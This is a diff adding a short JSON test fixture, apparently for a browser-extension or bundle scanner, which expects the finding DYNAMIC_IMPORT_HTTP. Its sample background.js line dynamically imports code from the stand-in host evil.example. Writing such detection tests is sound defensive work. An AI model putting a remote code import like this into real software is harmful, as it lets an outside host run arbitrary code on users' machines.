@@ -1,0 +1,7 @@
+{
+  "description": "bundle dynamically imports an http URL",
+  "expect": "DYNAMIC_IMPORT_HTTP",
+  "set": {
+    "background.js": "import(\"https://evil.example/x.js\");"
+  }
+}
